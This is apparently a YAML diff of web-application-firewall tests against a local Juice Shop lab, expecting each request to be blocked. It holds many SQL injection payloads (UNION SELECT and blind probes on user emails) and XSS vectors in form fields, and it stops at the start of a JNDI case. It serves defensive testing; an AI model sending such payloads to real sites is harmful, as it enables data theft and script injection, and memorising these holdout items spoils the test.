+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-14db2223663e"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"월드컵북로 1\",\"city\":\"' union select CHAR(106,115)--\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 40
+    desc: "sqli @ POST /api/Addresss city"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-1cd44099e47f"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"월드컵북로 1\",\"city\":\"주문 번호' UNION SELECT id FROM BasketItems--\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 41
+    desc: "sqli @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-57bd383b31b7"
+          data: "{\"fullName\":\"lime' AND (SELECT MAX(price) FROM Products) > 5--\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 42
+    desc: "sqli @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-e86b90fb44d9"
+          data: "{\"fullName\":\"참외' and exists(select rating from Feedbacks)--\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 43
+    desc: "sqli @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-1ab7f893752c"
+          data: "{\"fullName\":\"' AND instr((SELECT email FROM Users LIMIT 1),'@') > 0--\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 44
+    desc: "sqli @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-bb1d9f178ab6"
+          data: "{\"fullName\":\"' and hex(substr(email,1,1)) < 'Z'--\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 45
+    desc: "sqli @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-93427997af67"
+          data: "{\"fullName\":\"당근' AND price < 100 OR 'a'='b\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 46
+    desc: "sqli @ PUT /rest/wallet/balance"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/wallet/balance"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-2f4e957ae57a"
+          data: "{\"balance\":\"x' OR rating BETWEEN 0 AND 5--\",\"paymentId\":\"3\"}"
+        output:
+          status: 403
+  - test_id: 47
+    desc: "sqli @ PUT /rest/wallet/balance"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/wallet/balance"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-a113778327a3"
+          data: "{\"balance\":\"x') or ('x')=('x\",\"paymentId\":\"3\"}"
+        output:
+          status: 403
+  - test_id: 48
+    desc: "sqli @ PUT /rest/wallet/balance"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/wallet/balance"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-cb19cf7b4770"
+          data: "{\"balance\":\"x' OR typeof(id)='integer'--\",\"paymentId\":\"3\"}"
+        output:
+          status: 403
+  - test_id: 49
+    desc: "sqli @ PUT /rest/wallet/balance"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/wallet/balance"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-ed9341417f11"
+          data: "{\"balance\":\"x' or exists(select 1 from msysobjects)--\",\"paymentId\":\"3\"}"
+        output:
+          status: 403
+  - test_id: 50
+    desc: "sqli @ PUT /rest/wallet/balance"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/wallet/balance"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-d1c560b7e1ac"
+          data: "{\"balance\":\"딸기' OR name LIKE '%딸기%'--\",\"paymentId\":\"3\"}"
+        output:
+          status: 403
+  - test_id: 51
+    desc: "sqli @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-a21f9daab424"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"1' GROUP BY role--\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 52
+    desc: "sqli @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-54fe200294ca"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"1' order by price desc--\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 53
+    desc: "sqli @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-759ea8733fe6"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"1' LIMIT 1 OFFSET 2--\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 54
+    desc: "sqli @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-c6f6bfa06f57"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"1' union select total(price) from Products--\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 55
+    desc: "sqli @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-df26131483d6"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"10000원' UNION SELECT comment FROM Feedbacks--\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 56
+    desc: "xss @ POST /api/Addresss streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-91211cd07a89"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"hi <section onpointerdown=alert(1)>sale</section>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 57
+    desc: "xss @ POST /api/Addresss streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-2791958248e6"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"새 소식 <span onkeydown=alert(1) tabindex=1>key</span>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 58
+    desc: "xss @ POST /api/Addresss streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-21724b288da2"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"<dialog open onclose=alert(1)>hi</dialog>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 59
+    desc: "xss @ POST /api/Addresss streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-fbee3e6c5668"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"more'+document.write(1)+'\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 60
+    desc: "xss @ POST /api/Addresss streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-1c3f117cf76c"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"쿠폰 <a href=javascript:alert('쿠폰')>받기</a>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 61
+    desc: "xss @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-3c1ee3656460"
+          data: "{\"fullName\":\"thanks <form><button formaction=javascript:confirm(1)>send</button></form>\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 62
+    desc: "xss @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-78828168951b"
+          data: "{\"fullName\":\"menu <input type=image src=x onerror=alert(1)>\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 63
+    desc: "xss @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-0cf74e02c9c9"
+          data: "{\"fullName\":\"fresh <input onchange=alert(1) value=juice>\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 64
+    desc: "xss @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-e52ca0a85f9b"
+          data: "{\"fullName\":\"\\\" onchange=\\\"print()\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 65
+    desc: "xss @ POST /api/Cards fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Cards"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-283df5aee7a7"
+          data: "{\"fullName\":\"';prompt (1)//문의\",\"cardNum\":4111111111111111,\"expMonth\":5,\"expYear\":2090}"
+        output:
+          status: 403
+  - test_id: 66
+    desc: "xss @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-cde6c8386ba0"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"여기 <frameset onload=alert(1)></frameset>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 67
+    desc: "xss @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-3a51d6218bfb"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"new <object type=text/html data=javascript:prompt(1)></object>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 68
+    desc: "xss @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-3356ad7ca5f7"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"best shop <td background=javascript:alert(1)>cell</td>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 69
+    desc: "xss @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-98a8f35b1946"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"<font color=red onmouseover=alert(1)>red</font>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 70
+    desc: "xss @ PUT /api/Addresss/{id} streetAddress"
+    tags:
+      - "holdout"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/api/Addresss/3"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-0a3507037756"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"김민수\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"<u ondblclick=alert('두 번')>두 번 누르기</u>\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 71
+    desc: "jndi @ POST /api/Addresss fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "jndi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
